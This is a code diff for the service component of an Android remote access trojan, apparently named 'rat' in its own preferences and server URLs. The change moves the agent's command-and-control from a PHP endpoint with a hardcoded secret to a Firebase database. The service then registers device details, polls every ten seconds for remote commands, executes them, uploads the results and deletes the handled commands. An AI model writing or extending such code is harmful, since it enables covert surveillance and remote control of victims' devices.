@@ -15,64 +15,72 @@ import java.util.UUID
 class AgentService : Service() {
     private val scope = CoroutineScope(Dispatchers.IO)
     private lateinit var client: NetClient
+
     private val deviceId by lazy {
         val prefs = getSharedPreferences("rat", MODE_PRIVATE)
         prefs.getString("id", null) ?: UUID.randomUUID().toString().replace("-", "").substring(0, 12).also {
             prefs.edit().putString("id", it).apply()
         }
     }
+
     override fun onCreate() {
         super.onCreate()
         startForeground(1, buildNotification())
         client = NetClient()
         scope.launch {
-            register()
             while (true) {
-                try { poll() } catch (e: Exception) { e.printStackTrace() }
+                try {
+                    register()
+                    poll()
+                } catch (e: Exception) { e.printStackTrace() }
                 delay(10_000)
             }
         }
     }
+
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int) = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
 
     private suspend fun register() {
         try {
             val payload = JSONObject().apply {
-                put("action", "register")
-                put("id", deviceId)
                 put("name", "${Build.MANUFACTURER} ${Build.MODEL}")
                 put("model", Build.MODEL)
                 put("android", Build.VERSION.RELEASE)
+                put("last_seen", System.currentTimeMillis())
             }
-            client.post(payload.toString())
+            client.put("/devices/$deviceId.json", payload.toString())
         } catch (e: Exception) { e.printStackTrace() }
     }
+
     private suspend fun poll() {
-        val payload = JSONObject().apply { put("action", "poll"); put("id", deviceId) }
-        val resp = client.post(payload.toString())
-        if (resp.isNullOrEmpty()) return
+        val resp = client.get("/commands/$deviceId.json")
+        if (resp.isNullOrEmpty() || resp == "null") return
+
         val json = JSONObject(resp)
-        val cmd = json.optJSONObject("cmd") ?: return
-        val cmdId = cmd.optString("id")
-        val cmdName = cmd.optString("cmd")
-        val args = cmd.optJSONObject("args") ?: JSONObject()
-        val result = try {
-            Commands.execute(this, cmdName, args)
-        } catch (e: Exception) {
-            JSONObject().put("error", e.message ?: "error")
-        }
-        val resultPayload = JSONObject().apply {
-            put("action", "poll")
-            put("id", deviceId)
-            put("result", JSONObject().apply {
-                put("cmd_id", cmdId)
+        val keys = json.keys()
+        while (keys.hasNext()) {
+            val cmdKey = keys.next()
+            val cmd = json.optJSONObject(cmdKey) ?: continue
+            val cmdName = cmd.optString("cmd")
+            val args = cmd.optJSONObject("args") ?: JSONObject()
+
+            val result = try {
+                Commands.execute(this, cmdName, args)
+            } catch (e: Exception) {
+                JSONObject().put("error", e.message ?: "error")
+            }
+
+            val resultPayload = JSONObject().apply {
                 put("cmd", cmdName)
                 put("data", result)
-            }.toString())
+                put("created", System.currentTimeMillis())
+            }
+            client.post("/results/$deviceId.json", resultPayload.toString())
+            client.delete("/commands/$deviceId/$cmdKey.json")
         }
-        client.post(resultPayload.toString())
     }
+
     private fun buildNotification(): Notification {
         val chId = "agent"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
@@ -86,8 +94,8 @@ class AgentService : Service() {
             .setOngoing(true)
             .build()
     }
+
     companion object {
-        const val SERVER_URL = "https://sohanonlintesttt.ifree.page/rat.php"
-        const val SECRET = "sohan-rat-secret-change-me-2025"
+        const val FIREBASE_URL = "https://sohan-rat-default-rtdb.asia-southeast1.firebasedatabase.app"
     }
 }
